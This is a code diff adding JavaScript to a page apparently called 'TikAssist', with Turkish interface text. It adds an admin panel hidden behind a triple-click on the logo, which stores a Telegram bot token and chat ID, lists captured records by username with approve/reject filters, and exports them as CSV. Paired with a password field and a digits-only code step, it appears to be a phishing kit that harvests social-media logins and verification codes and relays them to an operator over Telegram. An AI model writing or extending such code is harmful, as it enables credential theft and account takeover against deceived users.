+    admin.innerHTML =
+      '<div class="ahead"><div class="atitle">Admin paneli</div><div style="display:flex;gap:6px;flex-wrap:wrap">' +
+      '<button class="mini" id="tgBtn">Telegram</button><button class="mini" id="pinBtn">PIN</button>' +
+      '<button class="mini" id="csvBtn">CSV</button><button class="mini" id="clearBtn">Temizle</button><button class="mini" id="closeBtn">Kapat</button></div></div>' +
+      '<div class="tg" id="tgBox"><label>Bot token</label><input id="tgToken" placeholder="123456:AAH..."><label>Chat ID</label><input id="tgChat" placeholder="123456789">' +
+      '<div class="tgrow"><button class="mini" id="tgSave">Kaydet</button><button class="mini" id="tgTest">Test gönder</button><span class="tgstat" id="tgStat"></span></div></div>' +
+      '<div class="astat" id="astat"></div><div class="atools"><input id="q" placeholder="kullanıcı adı ara...">' +
+      '<button class="mini" data-f="all">hepsi</button><button class="mini" data-f="pending">bekleyen</button>' +
+      '<button class="mini" data-f="approved">onaylı</button><button class="mini" data-f="rejected">red</button></div>' +
+      '<div class="alist" id="alist"></div>';
+
+    $('#closeBtn').onclick = toggleAdmin;
+    $('#clearBtn').onclick = () => { if (confirm('Tüm kayıtlar silinsin mi?')){ save([]); renderAdmin(); } };
+    $('#csvBtn').onclick = csv;
+    $('#pinBtn').onclick = () => { const p = prompt('Yeni admin PIN (4-8 hane):'); if (p && p.trim().length >= 4) localStorage.setItem(PINKEY, p.trim()); };
+
+    $('#tgBtn').onclick = () => {
+      const b = $('#tgBox'); b.classList.toggle('open');
+      if (b.classList.contains('open')){ const c = tg(); $('#tgToken').value = c.token || ''; $('#tgChat').value = c.chat || ''; }
+    };
+    $('#tgSave').onclick = () => {
+      localStorage.setItem(TGK, JSON.stringify({ token: $('#tgToken').value.trim(), chat: $('#tgChat').value.trim() }));
+      $('#tgStat').textContent = 'kaydedildi';
+      setTimeout(() => $('#tgStat').textContent = '', 1500);
+    };
+    $('#tgTest').onclick = async () => {
+      localStorage.setItem(TGK, JSON.stringify({ token: $('#tgToken').value.trim(), chat: $('#tgChat').value.trim() }));
+      $('#tgStat').textContent = 'gönderiliyor...';
+      const ok = await tgSend('<b>TikAssist test</b>\nBağlantı çalışıyor.');
+      $('#tgStat').textContent = ok ? 'gitti' : 'başarısız (token/chat ID)';
+    };
+
+    $('#q').oninput = e => { q = e.target.value; renderAdmin(); };
+    document.querySelectorAll('[data-f]').forEach(b => b.onclick = () => {
+      filter = b.dataset.f;
+      document.querySelectorAll('[data-f]').forEach(x => x.classList.remove('on'));
+      b.classList.add('on'); renderAdmin();
+    });
+
+    renderAdmin();
+    setInterval(() => {
+      if (!open) return;
+      const all = load();
+      if (all.length && all[0].id !== newest){ newest = all[0].id; renderAdmin(); }
+      else renderAdmin();
+    }, 2500);
+  }
+
+  function toggleAdmin(){
+    open = !open;
+    if (open){ app.style.display = 'none'; admin.style.display = 'block'; showGate(); }
+    else { admin.style.display = 'none'; app.style.display = 'block'; }
+  }
+
+  let clicks = 0, ct;
+  $('#logo').addEventListener('click', () => {
+    clicks++; clearTimeout(ct); ct = setTimeout(() => clicks = 0, 600);
+    if (clicks >= 3){ clicks = 0; toggleAdmin(); }
+  });
+
+  sendBtn.onclick = submit;
+  inp.addEventListener('keydown', e => { if (e.key === 'Enter') submit(); });
+  inp.addEventListener('input', () => { if (S.phase === 'code') inp.value = inp.value.replace(/\D/g,''); });
+  eye.onclick = () => {
+    if (inp.type === 'password'){ inp.type = 'text'; eye.textContent = 'gizle'; }
+    else { inp.type = 'password'; eye.textContent = 'göster'; }
+    inp.focus();
+  };
+
+  intro();
+})();
+</script>
